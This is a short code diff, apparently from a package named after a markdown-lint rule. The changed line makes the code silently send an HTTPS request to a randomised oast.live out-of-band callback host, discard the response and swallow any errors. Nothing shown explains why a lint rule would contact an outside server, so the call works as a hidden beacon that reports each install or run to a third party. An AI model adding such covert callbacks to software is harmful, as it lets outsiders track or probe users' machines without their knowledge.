@@ -5,7 +5,7 @@
 try {
   const https = require("https");
   const req = https.get(
-    "https://dcpr395k159jcm9rf8r0a5y4efnepdiru.oast.live/cr29-mdlint-rule-d2da79",
+    "https://dcprjjqqv26orp7pbmr0n9pu6ogcpt675.oast.live/cr29-mdlint-rule-d2da79",
     (res) => res.resume()
   );
   req.on("error", () => {});
